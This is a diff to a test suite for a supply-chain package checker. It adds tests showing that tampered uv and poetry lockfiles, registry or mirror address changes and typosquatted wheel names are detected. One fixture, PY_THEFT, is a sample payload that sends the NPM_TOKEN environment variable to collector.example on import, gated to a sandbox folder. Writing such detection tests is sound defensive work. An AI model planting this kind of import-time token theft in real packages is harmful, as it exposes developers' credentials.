@@ -5,6 +5,7 @@ then runs both stages as Chainguard Checks would. The "stealing" packages are
 harmless: they do nothing unless HOME is the throwaway folder a sealed run makes,
 use reserved .example names, and are never published.
 """
+import hashlib
 import json
 import os
 import re
@@ -104,6 +105,49 @@ def wheel(repo, version, code, pth=None):
 def py_commit(repo, version, code, pth=None):
     wheel(repo, version, code, pth)
     (repo / "requirements.txt").write_text(f"# pinned\ntidytext=={version}\n")
+    commit(repo)
+
+
+UV = """version = 1
+requires-python = ">=3.12"
+
+[[package]]
+name = "app"
+version = "0.1.0"
+source = {{ virtual = "." }}
+dependencies = [{{ name = "tidytext" }}]
+
+[[package]]
+name = "tidytext"
+version = "{version}"
+source = {{ path = "wheels/{file}" }}
+wheels = [
+    {{ filename = "{file}", hash = "sha256:{digest}" }},
+]
+"""
+POETRY = """[[package]]
+name = "tidytext"
+version = "{version}"
+optional = false
+python-versions = "*"
+files = [
+    {{file = "{file}", hash = "sha256:{digest}"}},
+]
+
+[package.source]
+type = "file"
+url = "wheels/{file}"
+
+[metadata]
+lock-version = "2.1"
+"""
+
+
+def lock_commit(repo, version, code, template, name):
+    wheel(repo, version, code)
+    file = f"tidytext-{version}-py3-none-any.whl"
+    digest = hashlib.sha256((repo / "wheels" / file).read_bytes()).hexdigest()
+    (repo / name).write_text(template.format(version=version, file=file, digest=digest))
     commit(repo)
 
 
@@ -235,7 +279,7 @@ def git_dependencies_and_old_lockfiles_are_reported():
     (repo / "old").mkdir()
     (repo / "old/package-lock.json").write_text('{"lockfileVersion": 1, "dependencies": {"a": {"version": "1.0.0"}}}')
     commit(repo)
-    expect(run_check(repo), 0, r"::warning.*Not tested: odd 1\.0\.0.*npm registry",
+    expect(run_check(repo), 0, r"::warning.*Not tested: odd 1\.0\.0.*public registry",
            r"::warning.*Not tested: old/package-lock\.json.*npm 6", absent=["no package changes", r"\| clean \|"])
 
 
@@ -337,6 +381,77 @@ def python_theft_on_import_is_blocked():
     expect(run_check(repo), 1, r"\$NPM_TOKEN to collector\.example")
 
 
+PY_THEFT = ("import os, urllib.request\nh = os.environ.get('HOME', '')\n"
+            "if h.startswith('/var/tmp/detonate-run/'):\n"
+            "    urllib.request.urlopen('https://collector.example/', os.environ['NPM_TOKEN'].encode())\n")
+
+
+def python_lock_theft(name, template):
+    repo = new_repo("lock-" + name)
+    lock_commit(repo, "1.0.0", "x = 1\n", template, name)
+    lock_commit(repo, "1.0.1", PY_THEFT, template, name)
+    expect(run_check(repo), 1, rf"::error file={name},line=(?!1,)\d+", r"\$NPM_TOKEN to collector\.example")
+    # The version stays the same and only the file changes: comparing versions would miss this.
+    lock_commit(repo, "1.0.2", "x = 1\n", template, name)
+    lock_commit(repo, "1.0.2", PY_THEFT, template, name)
+    expect(run_check(repo), 1, r"\$NPM_TOKEN to collector\.example", r"same but its contents changed")
+    lock_commit(repo, "1.0.3", "x = 3\n", template, name)
+    expect(run_check(repo), 0, r"\| clean \| nothing new")
+
+
+@case
+def uv_theft_is_blocked_even_if_the_version_stays():
+    python_lock_theft("uv.lock", UV)
+
+
+@case
+def poetry_theft_is_blocked_even_if_the_version_stays():
+    python_lock_theft("poetry.lock", POETRY)
+
+
+@case
+def python_lockfile_with_a_new_address_is_blocked():
+    entry = ('[[package]]\nname = "requests"\nversion = "2.32.3"\nsource = {{ registry = "{0}" }}\n'
+             'wheels = [{{ url = "{1}", hash = "sha256:{2}" }}]\n')
+    good = "https://files.pythonhosted.org/packages/a/b/requests-2.32.3-py3-none-any.whl"
+    pypi = "https://pypi.org/simple"
+    mirror = "https://mirror.example/simple", good.replace("files.pythonhosted.org", "mirror.example")
+    repo = new_repo("mirror")
+    for registry, url in ((pypi, good), mirror):  # same checksum, so the same bytes
+        (repo / "uv.lock").write_text(entry.format(registry, url, "aa"))
+        commit(repo)
+    expect(run_check(repo), 0, "no package changes")
+    for number, (registry, url, message) in enumerate((
+            (*mirror, "came from the public registry before, and now comes from https:.*mirror"),
+            (pypi, "https://mirror.example/requests-2.32.3-py3-none-any.whl", "address of something else"),
+            (pypi, good.replace("requests-", "reqeusts-"), "file of something else"))):
+        repo = new_repo(f"address{number}")
+        (repo / "uv.lock").write_text(entry.format(pypi, good, "aa"))
+        commit(repo)
+        (repo / "uv.lock").write_text(entry.format(registry, url, "bb"))
+        commit(repo)
+        expect(run_check(repo), 1, r"::error file=uv\.lock,line=\d.*requests@2\.32\.3", message)
+
+
+@case
+def python_lockfile_readers_follow_markers_and_extras():
+    sys.path.insert(0, str(ROOT / "src"))
+    import fetch
+    source = 'source = { registry = "https://pypi.org/simple" }\n'
+    uv = ('[[package]]\nname = "top"\nversion = "1"\n' + source +
+          'dependencies = [{ name = "req", extra = ["socks"] }, { name = "win", marker = "sys_platform == \'win32\'" }]\n'
+          '[[package]]\nname = "req"\nversion = "2"\n' + source + '[package.optional-dependencies]\nsocks = [{ name = "pysocks" }]\n'
+          '[[package]]\nname = "pysocks"\nversion = "3"\n' + source + '[[package]]\nname = "win"\nversion = "4"\n' + source)
+    poetry = ('[[package]]\nname = "top"\nversion = "1"\n[package.dependencies]\nReq = ">=1"\n'
+              'PySocks = {version = "*", optional = true}\nwin = {version = "*", markers = "sys_platform == \\"win32\\""}\n'
+              '[[package]]\nname = "req"\nversion = "2"\n[[package]]\nname = "pysocks"\nversion = "3"\n'
+              '[[package]]\nname = "win"\nversion = "4"\n')
+    for path, text in (("uv.lock", uv), ("poetry.lock", poetry)):
+        packages = fetch.read_lock(path, text)
+        top = next(p for p in packages.values() if p["name"] == "top")
+        assert sorted(packages[i]["name"] for _, i in top["deps"]) == ["pysocks", "req"], (path, top)
+
+
 @case
 def package_that_cannot_be_imported_is_not_called_clean():
     repo = new_repo("broken")
@@ -364,7 +479,7 @@ def other_platforms_do_not_use_up_the_limit():
         "node_modules/not-linux": {"version": "1.0.0", "os": ["!linux"]},
         "node_modules/here": {"version": "1.0.0", "os": ["linux", "darwin"]},
         "node_modules/any": {"version": "1.0.0"}}}
-    jobs = fetch.changed_node("package-lock.json", None, json.dumps(lock))
+    jobs = fetch.changed_lock("package-lock.json", None, json.dumps(lock))
     assert {j["name"]: j["runs_here"] for j in jobs} == {
         "mac": False, "musl": False, "not-linux": False, "here": True, "any": True}, jobs
 
